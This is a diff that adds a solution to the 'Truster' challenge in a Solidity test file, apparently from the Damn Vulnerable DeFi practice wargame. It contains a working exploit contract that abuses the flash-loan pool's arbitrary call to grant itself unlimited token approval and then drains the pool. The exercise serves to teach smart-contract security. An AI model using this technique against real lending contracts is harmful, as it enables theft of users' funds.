@@ -51,7 +51,8 @@ contract TrusterChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_truster() public checkSolvedByPlayer {
-        
+        Hacker hacker = new Hacker(token, pool);
+        hacker.attack(recovery, TOKENS_IN_POOL);
     }
 
     /**
@@ -64,5 +65,24 @@ contract TrusterChallenge is Test {
         // All rescued funds sent to recovery account
         assertEq(token.balanceOf(address(pool)), 0, "Pool still has tokens");
         assertEq(token.balanceOf(recovery), TOKENS_IN_POOL, "Not enough tokens in recovery account");
+    }
+}
+
+contract Hacker {
+    DamnValuableToken public token;
+    TrusterLenderPool public pool;
+    constructor(DamnValuableToken _token, TrusterLenderPool _pool) {
+        token = _token;
+        pool = _pool;
+    }
+    
+    function attack(address recovery, uint256 amount) external {
+        address target = address(token);
+        bytes memory data = abi.encodeCall(
+            token.approve,
+            (address(this), type(uint256).max)
+        );
+        pool.flashLoan(0, address(this), target, data);
+        token.transferFrom(address(pool), recovery, amount);
     }
 }
